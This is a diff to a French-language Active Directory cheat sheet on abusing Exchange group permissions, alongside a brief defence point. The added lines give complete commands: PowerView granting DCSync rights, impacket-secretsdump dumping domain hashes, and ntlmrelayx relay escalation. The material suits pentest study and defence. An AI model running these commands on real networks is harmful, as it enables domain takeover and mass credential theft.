@@ -50,5 +50,6 @@ sections:
       - "**Parade** : vider ces groupes des comptes humains, surveiller leurs membres, patcher Exchange."
   - titre: Outils
     points:
-      - "PowerView `Add-DomainObjectAcl -TargetDomain -PrincipalIdentity utilisateur -Rights DCSync`"
-      - "`ntlmrelayx.py --escalate-user utilisateur` — accorde les droits DCSync après un relais"
+
+      - "Depuis un compte de « Exchange Windows Permissions » (ou SYSTEM sur un serveur Exchange) : PowerView `Add-DomainObjectAcl -TargetIdentity 'DC=domaine,DC=lab' -PrincipalIdentity utilisateur -Rights DCSync -Verbose` — le groupe a `WriteDacl` sur le domaine, d'où l'octroi de DCSync ; puis `impacket-secretsdump -just-dc domaine.lab/utilisateur:motdepasse@10.0.0.10`."
+      - "Par relais (compte machine d'Exchange, via PrivExchange ou `printerbug.py`) : `ntlmrelayx.py -t ldap://dc01.domaine.lab --escalate-user utilisateur --no-dump --no-acl` — ajoute l'utilisateur à « Exchange Windows Permissions » puis lui accorde DCSync."
